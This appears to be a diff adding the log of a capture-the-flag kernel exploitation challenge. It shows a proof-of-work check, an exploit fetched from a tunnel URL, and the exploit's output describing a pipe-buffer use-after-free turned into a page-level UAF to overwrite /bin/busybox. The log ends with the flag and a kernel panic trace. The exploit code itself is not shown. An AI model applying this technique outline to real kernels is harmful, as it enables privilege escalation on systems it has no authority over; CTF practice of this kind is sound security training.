@@ -1,0 +1,55 @@
+================================
+[!] solver/solve_pow.py <prefix> can caculate answer!
+[+] Prefix: z80XXqib1UBk7A97
+[!] Your Answer : 41436793
+[+] Correct PoW!
+================================
+[!] Start !!!!!
+[?] NEED_UPLOAD_EXPLOIT (y/n)y
+[!] Give me your exploit url, you can run **/tmp/exploit**
+[!] Input your exploit url : https://conditioning-prot-pupils-paint.trycloudflare.com/official_exploit_original
+[!] Wait ... your challenge will start ...
+Exploit supplied
+c[?7l[2J[0mSeaBIOS (version 1.16.3-debian-1.16.3-2)
+
+
+iPXE (https://ipxe.org) 00:03.0 CA00 PCI2.10 PnP PMM+0EFCAE00+0EF0AE00 CA00
+Press Ctrl-B to configure iPXE (PCI 00:03.0)...                                                                               
+
+
+Booting from ROM..c[?7l[2J~ $ /tmp/e
+[!] Success prepare victim obj and pipe buffer
+[!] Detect UAF!
+[!] UAF happend on 32
+[!] page origin from 31
+[!] Free origin fd make page level UAF
+[!] Try to spray file
+[!] change file to writable
+[!] Try to write /bin/busybox
+[!] Success to overwrite file 13
+~ $ exit
+CTF{I_want_to_erase_all_witches_before_they_are_even_born__I_will_erase_every_single_witch_in_every_universe__past_and_future_with_my_own_hands___I_dont_care_what_you_call_it__All_those_Magical_Girls_who_held_onto_their_hopes_and_fought_against_witches_I_dont_want_to_see_them_cry__I_want_them_to_stay_smiling_until_the_end__If_any_rule_or_law_stands_in_my_way__I_will_destroy_it__I_will_rewrite_it__That_is_my_prayer__That_is_my_wish__Now_grant_it__Incubator!!!}
+[   34.776848] Kernel panic - not syncing: Attempted to kill init! exitcode=0x00000000
+[   34.779278] CPU: 0 UID: 0 PID: 1 Comm: init Tainted: G           O        6.17.7 #1 PREEMPT(voluntary) 
+[   34.779718] Tainted: [O]=OOT_MODULE
+[   34.780030] Hardware name: QEMU Ubuntu 25.04 PC (i440FX + PIIX, 1996), BIOS 1.16.3-debian-1.16.3-2 04/01/2014
+[   34.780504] Call Trace:
+[   34.781473]  <TASK>
+[   34.781834]  vpanic+0x2fb/0x320
+[   34.782332]  panic+0x56/0x60
+[   34.782480]  do_exit+0x931/0xb00
+[   34.782598]  do_group_exit+0x2b/0x80
+[   34.782744]  __x64_sys_exit_group+0x13/0x20
+[   34.782918]  x64_sys_call+0x18b4/0x18c0
+[   34.783078]  do_syscall_64+0xa4/0x280
+[   34.783211]  entry_SYSCALL_64_after_hwframe+0x77/0x7f
+[   34.783589] RIP: 0033:0x467bed
+[   34.784033] Code: 48 89 c3 e9 d7 9a f9 ff 0f 1f 44 00 00 f3 0f 1e fa 48 c7 c6 e0 ff ff ff ba e7 00 00 00 eb 07 66 0f 1f 44 00 00 f4 89 d0 0f 05 <48> 3d 00 f0 ff ff 76 f3 f7 d8 64 89 06 eb ec 0f 1f 40 00 f3 0f 1e
+[   34.784836] RSP: 002b:00007ffc7fb87418 EFLAGS: 00000246 ORIG_RAX: 00000000000000e7
+[   34.785179] RAX: ffffffffffffffda RBX: 000000003ebed920 RCX: 0000000000467bed
+[   34.785380] RDX: 00000000000000e7 RSI: ffffffffffffffe0 RDI: 0000000000000000
+[   34.785623] RBP: 00007ffc7fb877e8 R08: 0000000000000002 R09: 0000000000000007
+[   34.785915] R10: 000000003ebeea50 R11: 0000000000000246 R12: 00007ffc7fb877e0
+[   34.786159] R13: 00007ffc7fb877f0 R14: 0000000000000000 R15: 0000000000000001
+[   34.786467]  </TASK>
+[   34.787157] Kernel Offset: 0x24000000 from 0xffffffff81000000 (relocation range: 0xffffffff80000000-0xffffffffbfffffff)
